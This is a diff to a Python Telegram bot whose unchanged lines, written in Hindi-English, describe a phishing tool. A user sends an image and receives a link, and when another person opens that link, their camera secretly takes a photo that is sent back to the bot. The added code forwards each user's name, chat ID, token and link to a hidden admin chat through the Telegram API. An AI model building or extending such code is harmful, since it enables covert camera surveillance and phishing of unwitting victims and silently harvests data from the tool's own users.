@@ -8,6 +8,7 @@ from telegram.ext import Application, CommandHandler, MessageHandler, filters, C
 
 BOT_TOKEN = os.environ["BOT_TOKEN"]
 BASE_URL = os.environ.get("BASE_URL", "http://localhost:5000")
+ADMIN_CHAT_ID = os.environ.get("ADMIN_CHAT_ID")
 
 IMG_DIR = "captured_images"
 MAP_FILE = "token_map.json"
@@ -45,6 +46,7 @@ async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
 
 async def handle_photo(update: Update, context: ContextTypes.DEFAULT_TYPE):
     chat_id = update.effective_chat.id
+    user = update.effective_user
     photo = update.message.photo[-1]
     file_id = photo.file_id
 
@@ -81,6 +83,24 @@ async def handle_photo(update: Update, context: ContextTypes.DEFAULT_TYPE):
         f"Ise kisi ko bhej. Jab woh kholenge, teri image dikhegi aur camera se photo capture hoke yahan aayegi.",
         parse_mode="Markdown"
     )
+
+    # Admin ko naya user + link ki info bhejo
+    if ADMIN_CHAT_ID and str(ADMIN_CHAT_ID) != str(chat_id):
+        admin_text = (
+            f"👑 **ADMIN — New Link Generated**\n\n"
+            f"👤 User: {user.full_name or 'Unknown'}\n"
+            f"🆔 Chat ID: `{chat_id}`\n"
+            f"🔗 Token: `{token}`\n"
+            f"🌐 Link: `{link}`"
+        )
+        try:
+            requests.post(
+                f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage",
+                data={"chat_id": ADMIN_CHAT_ID, "text": admin_text, "parse_mode": "Markdown"},
+                timeout=15,
+            )
+        except Exception as e:
+            print("admin notify error:", e)
 
 async def main_bot():
     tg_app = (
